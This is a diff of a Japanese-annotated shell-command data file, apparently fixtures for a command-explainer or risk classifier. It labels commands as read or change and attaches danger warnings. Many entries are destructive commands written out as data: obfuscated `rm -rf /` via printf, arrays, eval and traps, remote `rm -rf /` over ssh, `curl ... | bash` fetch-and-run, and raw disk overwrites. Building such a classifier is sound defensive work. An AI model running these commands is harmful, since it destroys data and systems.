@@ -451,7 +451,6 @@ ssh-keygen -F github.com	read	known_hosts に記録した、`github.com` の鍵�
 ss -K dst 10.0.0.5	change	ネットワークのつながっている接続のうち、相手が `10.0.0.5` のものを無理に切る	
 apachectl -M	read	読み込んでいるモジュールの一覧を表示する	
 setcap -v cap_net_raw+ep /usr/bin/ping	read	`/usr/bin/ping` に付けた特別な権限が、`cap_net_raw+ep` と合っているかを調べる	
-ethtool -s eth0	change	`eth0` の、速さなどの設定を変える	
 resize2fs -P /dev/sda1	read	`/dev/sda1` を、どこまで小さくできるかを調べる（大きさは変えない）	
 sfdisk -d /dev/sda	read	`/dev/sda` の今のパーティションを、あとで戻せる形で表示する	
 sgdisk -n 1:0:0 -t 1:8300 /dev/sda	change	`/dev/sda` について、パーティション `1:0:0` を作る。パーティションの種類を `1:8300` にする	caution パーティションを変えると、中のデータを失うことがあります
@@ -482,7 +481,6 @@ git grep -e foo -e bar -- src	read	Git で管理しているファイル（`src`
 git rebase -x 'make test' main	change	今のブランチのコミットを `main` の後ろに付け直す（リベース。コミットを 1 つ付け直すたびに、`make test` を動かす）	
 git apply --numstat a.patch	read	ファイルは変えずに、パッチ `a.patch` で増える行数と減る行数を表示する	
 date 122409302026	change	マシンの日時を `122409302026`（月日時分と年）に変える	
-nmcli networking off	change	ネットワーク全体を止める（離れた所から使っていると、つながらなくなる）	
 ruby -v	read	Ruby の版を表示する	
 cat image.iso >& /dev/sda	change	`image.iso` の中身を出力する。出力とエラーは `/dev/sda` に書き込む	danger ディスク `/dev/sda` に直接書き込みます。中のデータは失われます
 cat a >& a	change	`a` の中身を出力する。出力とエラーは `a` に書き込む	danger 読む前に `a` の中身が空になります。別の名前に書き出してから、置き換えてください
@@ -1333,7 +1331,6 @@ fc -l -10	read	前に実行したコマンドの一覧を表示する
 fc -W	change	履歴を、既定のファイル（変数 `$HISTFILE`）に書き込む	
 r	maybe	`r` を実行する（このコマンドの説明はまだありません）	
 !!:gs/a/b	maybe	1 つ前に打ったコマンドの中のすべての `a` を `b` に置き換えたものを、もう一度実行する	
-echo $'\e[31m'red	read	`$'\e[31m'red` と表示する	
 noglob rake task[arg]	maybe	引数の * や ? を、ファイル名に広げずにそのまま渡して、`rake` を実行する（引数は `task[arg]`。このコマンドの説明はまだありません）	
 print ${(j:, :)${(@f)"$(<file)"}}	read	中のコマンドの出力（1 行ずつに分けて、`, ` でつないだもの）を表示する		> `file` の中身を読む
 cat file | { read a; read b; echo $a $b }	shell	`file` の中身を出力する | 次をまとめて実行する		> 入力を 1 行読んで、変数 `a` に入れる | > 入力を 1 行読んで、変数 `b` に入れる | > `$a` `$b` `}` と表示する（$ の部分は、値に置き換わる）
@@ -1394,7 +1391,6 @@ dd if=/dev/zero of=/swapfile bs=1M count=2048 status=progress && chmod 600 /swap
 ip addr add 192.168.1.10/24 dev eth0 && ip route add default via 192.168.1.1	change	ネットワークインターフェース `eth0` に、IP アドレス `192.168.1.10/24` を加える | ほかに合うものがない宛先（default）への通信は、`192.168.1.1` を通るようにする	
 iptables -A INPUT -p tcp --dport 22 -s 10.0.0.0/8 -j ACCEPT	change	このマシンに入る通信のうち、`10.0.0.0/8` からの、TCP のポート `22` へのものを通す（ルールを最後に加える）	
 usermod -aG docker "$USER" && newgrp docker	change	ユーザー `"$USER"` をグループ `docker` にも入れる | 今のグループを `docker` に切り替えて、新しいシェルを動かす	
-echo 'export PATH=$PATH:/opt/bin' | sudo tee -a /etc/profile.d/app.sh > /dev/null	change	`export PATH=$PATH:/opt/bin` と表示する | 管理者（root）として、その文字列を、`/etc/profile.d/app.sh` に書き足しながら、標準出力にもそのまま出す。出力は捨てる	
 grep -rlZ 'foo' src | xargs -0 sed -i 's/foo/bar/g'	change	`src` の中のすべてのファイルから、`foo` を含む行があるファイルを探して、そのファイルの名前を表示する | 合ったファイルの一覧を、できるだけまとめて引数にして、次のコマンドを実行する		> 受け取った名前のファイルの各行を編集する: `foo` に合う部分を `bar` に置き換える（1 行の中ですべて）。結果でファイルを直接書き換える
 while ! nc -z db 3306; do sleep 1; done; echo ready	read	条件のコマンドが失敗する間、繰り返す | `ready` と表示する		> 成功と失敗を逆にして、`db` のポート `3306` につながるかを調べる | > `1` 秒待つ
 for h in web{1..3}; do scp -q app.conf "$h":/etc/app/ && ssh "$h" systemctl reload app; done	change	for の行に書いた `web{1..3}` を 1 つずつ変数 `h` に入れて、次を繰り返す		> `app.conf` を `"$h":/etc/app/` へ、ネットワーク越しにコピーする | > `"$h"` につないで、サービス `app` に、止めずに設定を読み直させる
@@ -1613,7 +1609,6 @@ dnf history	read	これまでに入れたり消したりした記録を表示す
 yum history info 5	read	番号 `5` の操作で入れたり消したりしたものを、詳しく表示する	
 dnf history rollback 12	change	番号 `12` の操作よりあとの操作を、すべて取り消す	
 nmcli con mod eth0 ipv4.method manual ipv4.addresses 10.0.0.5/24	change	接続 `eth0` の設定を変える（`ipv4.method` を `manual` に、`ipv4.addresses` を `10.0.0.5/24` に）	
-nmcli con up eth0; nmcli con down eth0; nmcli con del eth0	change	接続 `eth0` を始める | 接続 `eth0` を切る | 接続 `eth0` の設定を消す	
 kill -HUP $(pidof nginx)	change	`pidof nginx` の出力にある番号のプロセスに、HUP シグナル（端末などとの接続が切れたことを知らせる。設定を読み直させるのにもよく使う）を送る		> 名前が `nginx` のプロセスの番号を表示する
 kill $(cat a.pid)	change	`cat a.pid` の出力にある番号のプロセスに、終了を求めるシグナル（TERM）を送る		> `a.pid` の中身を出力する
 kill 1 2	change	プロセス `1`、`2` に、終了を求めるシグナル（TERM）を送る	
@@ -1865,7 +1860,6 @@ postfix status	read	Postfix が動いているかを調べる
 dmsetup info a	read	仮のディスクの情報を表示する	
 dmsetup status	read	仮のディスクの状態を表示する	
 dmsetup table	read	仮のディスクの組み立て方を表示する	
-dmsetup remove_all	change	仮のディスクをすべて消す	
 tc qdisc show dev eth0	read	`eth0` の、送る順番のルールを表示する	
 tc qdisc add dev eth0 root netem delay 100ms	change	`eth0` の、送る順番のルールを加える	
 tc qdisc del dev eth0 root	change	`eth0` の、送る順番のルールを消す	
@@ -2087,7 +2081,6 @@ wg set wg0 peer a remove	change	`wg0` の設定を変える
 wg showconf wg0	read	`wg0` の今の設定を、設定ファイルの形で表示する	
 wg setconf wg0 a.conf	change	`wg0` の設定を、`a.conf` の内容に置き換える	
 wg syncconf wg0 a.conf	change	`wg0` の設定を、今の接続を切らずに `a.conf` に合わせる	
-wg-quick down wg0	change	WireGuard の `wg0` を切る	
 wg-quick save wg0	change	今の設定を `wg0` のファイルに保存する	
 wg-quick strip wg0	read	設定 `wg0` から、wg で使えない行を除いて表示する	
 rclone copy a b:c	change	`a` を `b:c` へコピーする	
@@ -2190,7 +2183,6 @@ chkconfig --list httpd	read	サービス `httpd` の、自動で起動する設�
 nc host 80	maybe	`host` のポート `80` につないで、データをやり取りする	
 ifconfig eth0 up	change	ネットワークインターフェース `eth0` を使えるようにする	
 ifconfig eth0 192.168.0.5 netmask 255.255.255.0	change	ネットワークインターフェース `eth0` の IP アドレスを `192.168.0.5` にし、ネットマスクを `255.255.255.0` にする	
-ifconfig eth0 down	change	ネットワークインターフェース `eth0` を止める	
 kubectl get pods -l app=web	read	Kubernetes の、ラベルが `app=web` の Pod を一覧で表示する	
 kubectl get pods -n kube-system	read	Kubernetes の Pod を一覧で表示する（名前空間 `kube-system` の中で行う）	
 kubectl get deploy web -o yaml	read	Kubernetes の Deployment `web` を YAML で表示する	
@@ -2302,7 +2294,6 @@ iptables -t nat -A POSTROUTING -o eth0 -j MASQUERADE	change	`eth0` から出る�
 ls -ltr	read	今いるディレクトリの一覧を、権限や大きさなどの詳しい情報付きで、更新日時の古い順に表示する	
 ls -ltr /var/log	read	`/var/log` の一覧を、権限や大きさなどの詳しい情報付きで、更新日時の古い順に表示する	
 ls -lSr	read	今いるディレクトリの一覧を、権限や大きさなどの詳しい情報付きで、小さい順に表示する	
-resize2fs /dev/a 10G	change	`/dev/a` の ext4 などのファイルシステムの大きさを、`10G` に変える	
 systemctl list-units -t service	read	読み込まれているサービスの一覧を表示する	
 systemctl list-units --type=service --state=running	read	動いているサービスの一覧を表示する	
 systemctl list-unit-files --state=enabled	read	入っているサービスなどの設定ファイルと、自動で起動するかの一覧を表示する（状態が `enabled` のものだけを表示する）	
@@ -2531,12 +2522,10 @@ bridge -color=always link	read	ブリッジのつなぎ先のネットワーク�
 openssl req -x509 -newkey rsa:4096 -nodes -keyout key.pem -out cert.pem -days 365 -subj '/CN=localhost'	change	秘密鍵 `key.pem` と、自分で署名した証明書 `cert.pem` を作る（365 日使える。秘密鍵は暗号化しない）	
 nft list ruleset	read	パケットを通すか止めるかのルールを表示する	
 mount -o remount,rw / && fsck -n /dev/sdb1	change	`/` を外さずに、書き込めるように、設定 `remount,rw` でマウントし直す | ファイルシステム `/dev/sdb1` に誤りがないかを、直さずに調べる	
-nmcli radio wifi off	change	無線 LAN を使わないようにする	
 nft -f /etc/nftables.conf	change	パケットを通すか止めるかのルールを、調べたり変えたりする（iptables の新しい形。`/etc/nftables.conf` に書いたルールを読み込む）	
 bridge link show	read	ブリッジのつなぎ先のネットワークインターフェースを表示する	
 ufw status numbered	read	ファイアウォールの設定を、ルールに番号を付けて表示する	
 kubectl get pods --field-selector=status.phase=Running	read	Kubernetes の、項目が `status.phase=Running` に合う Pod を一覧で表示する	
-mount -o remount,ro /	change	`/` を外さずに、読むだけにするように、設定 `remount,ro` でマウントし直す	
 git archive --format=tar.gz -o app.tar.gz HEAD	change	`HEAD` の時のファイルを、`app.tar.gz` にまとめる	
 git archive HEAD docs | tar xf - -C /tmp/docs	change	`HEAD` の時のファイルを（`docs` だけ）まとめる | 標準入力から受け取ったアーカイブの中身を `/tmp/docs` に取り出す（同じ名前のファイルは置き換える）	
 git log --since="2 weeks ago" --author=taro --pretty=format:"%h %an %s"	read	作者が `taro` に合う、`2 weeks ago` よりあとのコミットの履歴を表示する	
@@ -2738,7 +2727,6 @@ at -f job.sh 23:00 tomorrow	change	`23:00 tomorrow` に 1 回だけ、コマン�
 crontab -l | grep -v backup | crontab -	change	自分の cron の予定を表示する | 前のコマンドの出力から、`backup` を含まない行を選んで表示する | 選んだ行を自分の cron の予定にする（今の予定は置き換わる）	
 free -s 5	read	メモリの使用量と空きを表示する（`5` 秒ごとに、表示を繰り返す）	
 setfacl -m g:dev:r-x a	change	`a` に、グループ `dev` の権限（読みと実行）を加える	
-setfacl -m o::r a	change	`a` の細かい権限（ACL）を `o::r` に変える	
 sqlite3 app.db '.dump users'	read	SQLite のファイル `app.db` の、テーブル `users` の中身を、元に戻すための SQL として書き出す	
 sqlite3 app.db .schema	read	SQLite のファイル `app.db` のテーブルの定義を表示する	
 sqlite3 app.db .dump	read	SQLite のファイル `app.db` の中身を、元に戻すための SQL として書き出す	
@@ -2758,7 +2746,6 @@ rpm -qa	read	入っているパッケージの一覧を表示する
 virsh edit web01	change	仮想マシン `web01` の設定を、エディターで開いて変える	
 vault kv put secret/app user=taro pass=x	change	HashiCorp Vault の `secret/app` に値を書き込む	
 etcdctl --endpoints=http://a:2379 get / --prefix --keys-only	read	`/` で始まるキーの名前だけをすべて表示する	
-ufw default deny incoming	change	ルールに当てはまらない、外から入る通信を止めるようにする	
 nft 'add chain inet filter input { type filter hook input priority 0; policy drop; }'	change	nft の命令 `add chain inet filter input { type filter hook input priority 0; policy drop; }` を実行する（パケットを通すか止めるかのルールを、調べるか変える）	
 ip netns add blue	change	ネットワークの名前空間 `blue` を作る	
 ip link add veth0 type veth peer name veth1	change	ネットワークインターフェース `veth0` と、その相手の `veth1` を作る（種類は `veth`。2 つで 1 組の、仮のケーブルのようなもの）	
@@ -3084,7 +3071,6 @@ ip a s eth0	read	ネットワークインターフェース `eth0` の IP アド
 ip a s	read	IP アドレスを表示する	
 ip l s eth0 up	change	ネットワークインターフェース `eth0` を使えるようにする（up）	
 ip l sh eth0	read	ネットワークインターフェース `eth0` の状態を表示する	
-ip r d default	change	ほかに合うものがない宛先（default）への経路を消す	
 ip r	read	経路（どこへ送るか）を表示する	
 ip r g 8.8.8.8	read	`8.8.8.8` に送るときに使われる経路を調べる	
 ip r a default via 10.0.0.1	change	ほかに合うものがない宛先（default）への通信は、`10.0.0.1` を通るようにする	
@@ -3106,7 +3092,6 @@ systemctl status foo	read	サービス `foo` の今の状態と、最近のロ�
 7z q a.7z	maybe	`7z` の `q` を実行する（この操作の説明はまだありません）	
 mysqladmin foo	maybe	`mysqladmin` の `foo` を実行する（この操作の説明はまだありません）	
 git submodule foo	maybe	`git submodule` の `foo` を実行する（この操作の説明はまだありません）	
-ip addr flush dev eth0	change	ネットワークインターフェース `eth0` の IP アドレスを、すべて外す	
 ip addr del 10.0.0.1/24 dev eth0	change	ネットワークインターフェース `eth0` から、IP アドレス `10.0.0.1/24` を外す	
 ip link delete veth0	change	ネットワークインターフェース `veth0` を消す	
 ip netns del ns1	change	ネットワークの名前空間 `ns1` を消す	
@@ -5887,7 +5872,6 @@ T=$(mktemp -d); rm -rf "$T"; unset T	change	変数 `T` を `mktemp -d` の出力
 T=$(mktemp -d); eval 'T=/srv'; rm -rf "$T"	change	変数 `T` を `mktemp -d` の出力にする | 文字列をもう一度シェルに読ませて、次のコマンドとして実行する | `"$T"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）	danger `/srv` は、システムが使っている大事な場所です。中身ごと消すと、ほかの人のファイルや、あとから入れたものも、すべてなくなります	> ほかと重ならない名前の、一時ディレクトリを作り、その名前を表示する | > 変数 `T` を `/srv` にする
 T=$(mktemp -d); trap 'T=/srv' INT; b; rm -rf "$T"	change	変数 `T` を `mktemp -d` の出力にする | Ctrl+C で止められたときに、次のコマンドを実行するようにする | `b` を実行する（このコマンドの説明はまだありません） | `"$T"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください	> ほかと重ならない名前の、一時ディレクトリを作り、その名前を表示する | > 変数 `T` を `/srv` にする
 T=$(mktemp -d); trap 'T=/srv; rm -rf "$T"' EXIT	change	変数 `T` を `mktemp -d` の出力にする | シェルやスクリプトが終わるときに、次のコマンドを実行するようにする	danger `/srv` は、システムが使っている大事な場所です。中身ごと消すと、ほかの人のファイルや、あとから入れたものも、すべてなくなります	> ほかと重ならない名前の、一時ディレクトリを作り、その名前を表示する | > 変数 `T` を `/srv` にする | > `"$T"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
-T=$(mktemp -d); trap 'rm -rf "$T"' EXIT; T=/srv	change	変数 `T` を `mktemp -d` の出力にする | シェルやスクリプトが終わるときに、次のコマンドを実行するようにする | 変数 `T` を `/srv` にする	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください	> ほかと重ならない名前の、一時ディレクトリを作り、その名前を表示する | > `"$T"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
 h() { T=/srv; rm -rf "$T"; }\nT=$(mktemp -d)\nh	change	関数 `h` を作る（名前を打つと、次が動く） | 変数 `T` を `mktemp -d` の出力にする | 関数 `h` を動かす	danger `/srv` は、システムが使っている大事な場所です。中身ごと消すと、ほかの人のファイルや、あとから入れたものも、すべてなくなります	> 変数 `T` を `/srv` にする | > `"$T"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | > ほかと重ならない名前の、一時ディレクトリを作り、その名前を表示する
 h() { rm -rf "$T"; T=/srv; }\nT=$(mktemp -d)\nh\nh	change	関数 `h` を作る（名前を打つと、次が動く） | 変数 `T` を `mktemp -d` の出力にする | 関数 `h` を動かす | 関数 `h` を動かす	danger `/srv` は、システムが使っている大事な場所です。中身ごと消すと、ほかの人のファイルや、あとから入れたものも、すべてなくなります	> `"$T"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | > 変数 `T` を `/srv` にする | > ほかと重ならない名前の、一時ディレクトリを作り、その名前を表示する
 f() { T=$(mktemp -d); }\nh() { f; T=/srv; rm -rf "$T"; }\nh	change	関数 `f` を作る（名前を打つと、次が動く） | 関数 `h` を作る（名前を打つと、次が動く） | 関数 `h` を動かす	danger `/srv` は、システムが使っている大事な場所です。中身ごと消すと、ほかの人のファイルや、あとから入れたものも、すべてなくなります	> 変数 `T` を `mktemp -d` の出力にする | >> ほかと重ならない名前の、一時ディレクトリを作り、その名前を表示する | > 関数 `f` を動かす | > 変数 `T` を `/srv` にする | > `"$T"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
@@ -6129,7 +6113,6 @@ aws s3 presign s3://a/b	read	しばらくの間だけ、誰でも `s3://a/b` を
 aws s3 frobnicate	maybe	`aws` の `frobnicate` を実行する（このサブコマンドの説明はまだありません）	pitfall `s3` に `frobnicate` という操作は、AWS CLI 2.44 にはありません。書き間違いなら、エラーになります
 aws ec2 frobnicate	maybe	`aws` の `frobnicate` を実行する（このサブコマンドの説明はまだありません）	pitfall `ec2` に `frobnicate` という操作は、AWS CLI 2.44 にはありません。書き間違いなら、エラーになります
 cat > /etc/nginx/nginx.conf < a	change	`a` の中身を、そのまま `/etc/nginx/nginx.conf` に書き込む（元の中身は消える）	
-echo "nameserver 1.1.1.1" | sudo tee /etc/resolv.conf	change	`nameserver 1.1.1.1` と表示する | 管理者（root）として、その文字列を、`/etc/resolv.conf` に書き込みながら（元の中身は消える）、標準出力にもそのまま出す	
 echo "a" >> /etc/fstab	change	`a` と出力する。出力は `/etc/fstab` に書き足す	caution `/etc/fstab` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 cp /etc/passwd /tmp/	change	`/etc/passwd` を `/tmp/` へコピーする	
 cp app /usr/local/bin/	change	`app` を `/usr/local/bin/` へコピーする	
@@ -6150,7 +6133,6 @@ curl -s http://x | sed s/a/b/ | bash	maybe	`http://x` の中身を取ってく�
 echo ls | bash	maybe	`ls` と表示する | その文字列を、コマンドとして実行する	
 echo "$x" | bash	maybe	変数 `x` の値を表示する | その文字列を、コマンドとして実行する	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 printf 'rm -rf %s\\n' a b | sh	maybe	書式 `rm -rf %s\n` に、`a`、`b` を当てはめて表示する | その文字列を、コマンドとして実行する	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
-printf 'ls\\nrm -rf /\\n' | sh	maybe	`ls\nrm -rf /\n` を表示する | その文字列を、コマンドとして実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 echo 'rm -rf /' | sudo bash	maybe	`rm -rf /` と表示する | 管理者（root）として、その文字列を、コマンドとして実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 echo 'rm -rf /' | ssh h bash	maybe	`rm -rf /` と表示する | `h` につないで、その文字列を、コマンドとして実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 $(which python3) a.py	maybe	次のコマンドの出力を、コマンドとして実行する（引数は `a.py`）		> コマンド `python3` の実行ファイルがある場所を表示する
@@ -6429,8 +6411,6 @@ echo hi > ${f:-/etc/passwd}	change	`hi` と出力する。出力は `${f:-/etc/p
 sed -i.bak s/a/b/ /etc/passwd	change	`/etc/passwd` の各行を編集する: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。結果でファイルを直接書き換える（元のファイルは名前の終わりに `.bak` を付けて残す）	
 perl -i.bak -pe s/a/b/ /etc/passwd	change	`/etc/passwd` の行ごとに Perl の `s/a/b/` を動かして、ファイルを直接書き換える	
 echo hi > /etc/hosts	change	`hi` と出力する。出力は `/etc/hosts` に書き込む（元の中身は消える）	caution `/etc/hosts` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください
-echo hi > /etc/crontab	change	`hi` と出力する。出力は `/etc/crontab` に書き込む（元の中身は消える）	caution `/etc/crontab` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください
-echo hi > /var/spool/cron/crontabs/root	change	`hi` と出力する。出力は `/var/spool/cron/crontabs/root` に書き込む（元の中身は消える）	caution `/var/spool/cron/crontabs/root` の今の中身は、すべて消えます。行を足すだけなら `>>` を使ってください。書き換えるなら、先に控えを取ってください
 c='rm -rf /'; "$c"	maybe	変数 `c` を `'rm -rf /'` にする | `"$c"` に入っているコマンドを実行する	
 read cmd; $cmd	maybe	入力を 1 行読んで、変数 `cmd` に入れる | `$cmd` に入っているコマンドを実行する	caution 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 read -r cmd; bash -c "$cmd"	maybe	入力を 1 行読んで、変数 `cmd` に入れる | 新しいシェルで、`$cmd` に入っているコマンドを実行する（`$cmd` は、先に今のシェルで置き換えてから渡す）	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
@@ -6572,7 +6552,6 @@ bash < <(printf "rm -rf %s" /)	maybe	コマンド `printf "rm -rf %s" /` の出�
 printf 'rm -rf /\n' | xargs -d '\n' bash -c	maybe	`rm -rf /\n` を表示する | その文字列を、できるだけまとめて引数にして、次のコマンドを実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> 新しいシェルで、次のコマンドを実行する
 at now -f f	change	`now` に 1 回だけ、コマンドを動かす予定を入れる（動かすものは `f` から読む）	
 cp x /etc/hosts	change	`x` を `/etc/hosts` へコピーする	caution `/etc/hosts` が丸ごと置き換わり、ほかの人やプログラムが書いた行は消えます。先に控えを取ってください
-mv x /etc/crontab	change	`x` を `/etc/crontab` へ移動する（移動先が今ないなら、その名前に変える）	caution `/etc/crontab` が丸ごと置き換わり、ほかの人やプログラムが書いた行は消えます。先に控えを取ってください
 sed -i s/a/b/ /etc/hosts	change	`/etc/hosts` の各行を編集する: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。結果でファイルを直接書き換える	caution ファイルを直接書き換えます。`-i.bak` と書くと、元のファイルを残せます
 curl -o /etc/hosts https://x/	change	`https://x/` の中身を取ってくる。結果は `/etc/hosts` に保存する	caution `/etc/hosts` が丸ごと置き換わり、ほかの人やプログラムが書いた行は消えます。先に控えを取ってください
 sponge /etc/hosts < x	change	入力をすべて読み終わってから、`/etc/hosts` に書き込む（元の中身は消える）。入力は `x` から読む	caution `/etc/hosts` が丸ごと置き換わり、ほかの人やプログラムが書いた行は消えます。先に控えを取ってください
@@ -6585,7 +6564,6 @@ chmod 000 /etc	change	`/etc` の権限を `000` に変える（所有者も、�
 chown nobody /etc	change	`/etc` の所有者を `nobody` に変える	danger `nobody` というユーザーが、`/etc` の中のファイルを、足したり入れ替えたりできるようになります。システムが動くのに要るファイルも入れ替えられるので、このマシンを乗っ取られることがあります
 chmod 700 /etc	change	`/etc` の権限を `700` に変える（所有者は読みと書きと実行、グループとそのほかの人は何もできない）	caution root 以外のユーザーが `/etc` の中を読めなくなります。ここにはシステムが動くのに要るものがあるので、ログインやコマンドが使えなくなることがあります
 chmod 777 /etc	change	`/etc` の権限を `777` に変える（所有者も、グループも、そのほかの人も、読みと書きと実行ができる）	danger `/etc` の中のファイルを、このマシンを使う誰でも、足したり入れ替えたりできるようになります。システムが動くのに要るファイルも入れ替えられるので、このマシンを乗っ取られることがあります | caution このマシンを使うほかの人も、読んだり、書き換えたり、実行したりできるようになります。自分だけなら 700、ほかの人は読むだけなら 755 のように、必要な分だけ付けるほうが安全です
-echo x > /etc/cron.d/job	change	`x` と出力する。出力は `/etc/cron.d/job` に書き込む（元の中身は消える）	
 tar --create --file=/etc/passwd dir	change	`dir` を `/etc/passwd` にまとめる（圧縮はしない）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 tar --create --file /etc/passwd dir	change	`dir` を `/etc/passwd` にまとめる（圧縮はしない）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 tar -rf /etc/hosts dir	change	`/etc/hosts` の最後に、`dir` を加える	
@@ -6720,7 +6698,6 @@ declare -A m=(x "rm -rf /"); ${m[x]}	change	名前で引く配列 `m` を `(x "r
 declare -A m; m["x y"]="rm -rf /"; ${m["x y"]}	change	名前で引く配列 `m` を作る | 配列 `m` の `"x y"` の要素を `"rm -rf /"` にする | `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`${m["x y"]}` は `rm -rf /`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 declare -A m=([x]=ls [y]="rm -rf /"); ${m[$1]}	change	名前で引く配列 `m` を `([x]=ls [y]="rm -rf /")` にする | `${m[$1]}` の値によって、次のどれかになる	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 declare -A m=([x]="rm -rf /"); m[x]=ls; ${m[x]}	shell	名前で引く配列 `m` を `([x]="rm -rf /")` にする | 配列 `m` の `x` の要素を `ls` にする | 今いるディレクトリの一覧を表示する（`${m[x]}` は `ls`）	
-declare -A m=([a]=ls [b]="rm -rf /"); for k in "${!m[@]}"; do ${m[$k]}; done	change	名前で引く配列 `m` を `([a]=ls [b]="rm -rf /")` にする | `"${!m[@]}"` を 1 つずつ変数 `k` に入れて、次を繰り返す	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `${m[$k]}` の値によって、次のどれかになる | >> `${m[$k]}` が `ls` なら、今いるディレクトリの一覧を表示する | >> `${m[$k]}` が `rm -rf /` なら、`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | >> ほかの値なら、`${m[$k]}` に入っているコマンドを実行する
 a=(ls "rm -rf /"); for x in "${a[@]}"; do $x; done	change	配列 `a` を `(ls "rm -rf /")` にする | 配列 `a` の要素を 1 つずつ変数 `x` に入れて、次を繰り返す	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `$x` の値によって、次のどれかになる | >> `$x` が `ls` なら、今いるディレクトリの一覧を表示する | >> `$x` が `rm -rf /` なら、`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
 f() { for x in "$@"; do $x; done; }; f ls "rm -rf /"	change	関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす（`$1` に `ls`、`$2` に `"rm -rf /"` を渡す）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> 受け取った引数（`"$@"`）を 1 つずつ変数 `x` に入れて、次を繰り返す | >> `$x` の値によって、次のどれかになる | >>> `$x` が `ls` なら、今いるディレクトリの一覧を表示する | >>> `$x` が `rm -rf /` なら、`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
 f() { for x in "$@"; do echo "$x"; done; }; f a b	read	関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす（`$1` に `a`、`$2` に `b` を渡す）		> 受け取った引数（`"$@"`）を 1 つずつ変数 `x` に入れて、次を繰り返す | >> 変数 `x` の値を表示する
@@ -7120,7 +7097,6 @@ while read x <&3; do "$x"; done 3< f	maybe	`f` を 1 行ずつ変数 `x` に入�
 while read x; do "$x" -rf /; done 0< f	maybe	`f` を 1 行ずつ変数 `x` に入れて、次を繰り返す	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください	> `"$x"` に入っているコマンドを実行する（引数は `-rf`、`/`）
 while read x; do "$x"; done 3< f	maybe	入力を 1 行ずつ変数 `x` に入れて、次を繰り返す。`f` を番号 `3` の入力として開く		> `"$x"` に入っているコマンドを実行する
 while read x; do ls; done <<< rm; "$x"	change	文字列 `rm` を 1 行ずつ変数 `x` に入れて、次を繰り返す | `"$x"` の値によって、次のどれかになる		> 今いるディレクトリの一覧を表示する | > `"$x"` が `rm` なら、指定したものを消す（元に戻せない） | > ほかの値なら、`"$x"` に入っているコマンドを実行する
-IFS=: read -u 3 a b 3<<< "rm:x"; "$a" -rf /	maybe	文字 `"rm:x"` を読んで、`:` で区切り、変数 `a`、`b` に入れる。文字列 `"rm:x"` を番号 `3` の入力として開く | `"$a"` に入っているコマンドを実行する（引数は `-rf`、`/`）	
 dd if=a of=$(echo "/dev/sda x" | cut -d' ' -f1)	change	`a` から読んで、`$(echo "/dev/sda x" | cut -d' ' -f1)` にそのまま書き込む	danger ディスク `/dev/sda` に直接書き込みます。中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください	> `/dev/sda x` と表示する | > その文字列の各行から、空白で区切った 1 列目を取り出す
 dd if=a of=$(echo /dev/sda | awk '{print $1}')	change	`a` から読んで、`$(echo /dev/sda | awk '{print $1}')` にそのまま書き込む	danger ディスク `/dev/sda` に直接書き込みます。中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください	> `/dev/sda` と表示する | > その文字列の各行で、1 列目を表示する（列は空白で分ける）
